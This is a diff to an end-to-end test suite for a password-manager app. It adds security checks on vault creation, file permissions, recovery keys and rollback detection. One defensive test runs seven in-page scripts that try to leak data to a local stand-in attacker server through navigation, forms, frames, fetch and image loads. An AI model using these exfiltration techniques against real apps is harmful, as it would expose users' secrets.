@@ -6,12 +6,15 @@
 // Never copies to the clipboard: on a developer's machine that is the real one.
 
 import assert from "node:assert/strict";
-import { readFileSync } from "node:fs";
+import { execFileSync } from "node:child_process";
+import { existsSync, readFileSync, statSync, writeFileSync } from "node:fs";
+import { createServer } from "node:http";
+import type { AddressInfo } from "node:net";
 import { join } from "node:path";
 import { after, before, test } from "node:test";
-import { App, Profile, annotate, describe } from "./driver.ts";
+import { setTimeout as sleep } from "node:timers/promises";
+import { App, Profile, TEST_VAULT_PASSWORD as PASSWORD, annotate, describe, until } from "./driver.ts";
 
-const PASSWORD = "correct horse battery staple";
 const NEW_PASSWORD = "a different long password";
 const SECRET = "s3cret-Entry-pw";
 
@@ -23,7 +26,6 @@ let failed = false;
 
 before(async () => {
   profile = new Profile();
-  vault = join(profile.dir, "test.vault");
   app = await App.start(profile);
 });
 after(async () => {
@@ -57,10 +59,31 @@ async function unlock(password: string) {
 
 step("first run offers to create a vault", async () => {
   await app.see("Create a new vault");
-  // The save dialog is a native window WebDriver can't reach, so make the
-  // vault through IPC. Setup.tsx is covered by the component tests.
-  assert.deepEqual(await app.invoke("create_vault", { path: vault, password: PASSWORD }), { ok: null });
-  await app.refresh();
+  const create = (args: object) => app.invoke("create_vault", { acceptWeak: false, ...args });
+  assert.match(JSON.stringify(await create({ password: "password" })), /weakPassword/);
+  assert.match(JSON.stringify(await create({ password: "short", acceptWeak: true })), /at least 8 characters/);
+
+  // Only the user can choose where files are read and written.
+  const path = join(profile.dir, "from-the-page.vault");
+  assert.match(JSON.stringify(await create({ password: PASSWORD, path })), /Choose a file first/);
+  assert.match(JSON.stringify(await app.invoke("open_vault", { password: PASSWORD, path })), /Choose a file first/);
+  assert.ok(!existsSync(path));
+});
+
+step("an existing vault opens, and entries can be deleted for good", async () => {
+  await app.stop();
+  vault = profile.addVault();
+  app = await App.start(profile);
+  await app.see("Vault locked");
+  await unlock(PASSWORD);
+  await app.click(item("Recovered"));
+  await app.button("Move to trash");
+  await app.button("Trash");
+  await app.click(item("Recovered"));
+  await app.button("Delete forever");
+  await app.button("Delete");
+  await app.see("Nothing here.");
+  await app.button("All items");
   await app.see("Nothing here.");
 });
 
@@ -90,6 +113,16 @@ step("the vault file holds nothing readable", async () => {
   }
 });
 
+step("other users can't read the vault file", async () => {
+  if (process.platform === "win32") {
+    // "(I)" marks access inherited from the folder.
+    const access = execFileSync("icacls", [vault], { encoding: "utf8" });
+    assert.ok(access.includes("(F)") && !access.includes("(I)"), access);
+  } else {
+    assert.equal(statSync(vault).mode & 0o777, 0o600);
+  }
+});
+
 step("search finds entries, but never by password", async () => {
   const search = "//input[@type='search']";
   await app.type(search, "someone");
@@ -101,9 +134,40 @@ step("search finds entries, but never by password", async () => {
 });
 
 step("the webview can't use anything it wasn't granted", async () => {
-  for (const cmd of ["plugin:dialog|message", "plugin:updater|check", "plugin:event|emit"]) {
+  for (const cmd of ["plugin:dialog|message", "plugin:dialog|open", "plugin:dialog|save", "plugin:updater|check", "plugin:event|emit"]) {
     const { error } = await app.invoke(cmd, {});
     assert.match(String(error), /not allowed/, cmd);
+  }
+});
+
+step("the webview can't take data out by leaving the page", async () => {
+  // Stands in for an attacker's server. The CSP doesn't cover navigation.
+  const requests: string[] = [];
+  const server = createServer((req, res) => {
+    requests.push(req.url ?? "");
+    res.end("elsewhere");
+  });
+  await new Promise<void>((done) => server.listen(0, "127.0.0.1", done));
+  try {
+    const url = `http://127.0.0.1:${(server.address() as AddressInfo).port}`;
+    const attempts = {
+      location: "location.href = url",
+      link: "const a = document.createElement('a'); a.href = url; document.body.append(a); a.click(); a.remove()",
+      form: "const f = document.createElement('form'); f.action = url; document.body.append(f); f.submit(); f.remove()",
+      open: "window.open(url)",
+      frame: "const i = document.createElement('iframe'); i.src = url; document.body.append(i); setTimeout(() => i.remove(), 400)",
+      fetch: "fetch(url).catch(() => {})",
+      image: "new Image().src = url",
+    };
+    for (const [name, script] of Object.entries(attempts)) {
+      await app.execute(`const url = arguments[0]; ${script};`, `${url}/${name}?stolen`);
+      await sleep(500);
+      assert.deepEqual(requests, [], name);
+    }
+    await app.see("Example Mail"); // still the app
+  } finally {
+    server.closeAllConnections();
+    server.close();
   }
 });
 
@@ -144,7 +208,13 @@ step("the unlock time can be changed", async () => {
 });
 
 step("a recovery key resets a forgotten password", async () => {
-  await app.button("Create recovery key");
+  await app.click("//div[span[normalize-space()='Recovery key']]//button[normalize-space()='Replace…']");
+  const confirm = "//div[@role='group']//form//input[@type='password']";
+  await app.type(confirm, "not the password");
+  await app.button("Replace recovery key");
+  await app.see("Your master password is wrong.");
+  await app.type(confirm, PASSWORD);
+  await app.button("Replace recovery key");
   await app.see("This is the only time it is shown.");
   recoveryKey = /(?:[A-Z2-7]{4}-){13}[A-Z2-7]{4}/.exec(await app.text())?.[0] ?? "";
   assert.ok(recoveryKey, "recovery key shown");
@@ -156,10 +226,21 @@ step("a recovery key resets a forgotten password", async () => {
   await app.type("//textarea[@id='recovery-key']", recoveryKey);
   await app.button("Unlock");
   await app.see("Set a new master password");
+  for (const cmd of ["list_entries", "has_recovery_key", "delete_backups"]) {
+    assert.match(JSON.stringify(await app.invoke(cmd, { trash: false })), /mustChangePassword/, cmd);
+  }
   await app.type("//input[@id='new-pw']", NEW_PASSWORD);
   await app.type("//input[@id='confirm-pw']", NEW_PASSWORD);
   await app.button("Change password");
+  // The used key is replaced, and the new one shown.
+  await app.see("This is the only time it is shown.");
+  const newKey = /(?:[A-Z2-7]{4}-){13}[A-Z2-7]{4}/.exec(await app.text())?.[0] ?? "";
+  assert.ok(newKey && newKey !== recoveryKey, "a new recovery key");
+  await app.click("//div[@class='recovery']//input[@type='checkbox']");
+  await app.button("Done");
   await app.click(item("Example Mail"));
+  await app.button("Lock");
+  assert.match(JSON.stringify(await app.invoke("unlock_with_recovery_key", { recoveryKey })), /wrongRecoveryKey/);
 });
 
 step("after a restart the vault is remembered and only the new password opens it", async () => {
@@ -173,4 +254,25 @@ step("after a restart the vault is remembered and only the new password opens it
   await app.click(item("Example Mail"));
   await app.button("Reveal");
   await app.see(SECRET);
+});
+
+step("an older version of the vault file put in its place is noticed", async () => {
+  const warning = "This vault file is an older version";
+  const old = readFileSync(vault);
+  await app.button("Move to trash");
+  await app.see("Nothing here.");
+  await app.button("Lock");
+  writeFileSync(vault, old);
+  for (let i = 0; i < 2; i++) {
+    await unlock(NEW_PASSWORD);
+    await app.see(warning);
+    await app.click(item("Example Mail"));
+    if (i === 0) await app.button("Lock");
+  }
+  await app.button("Use this version");
+  await until("the warning to go", async () => !(await app.text()).includes(warning));
+  await app.button("Lock");
+  await unlock(NEW_PASSWORD);
+  await app.click(item("Example Mail"));
+  assert.ok(!(await app.text()).includes(warning), "accepted for good");
 });
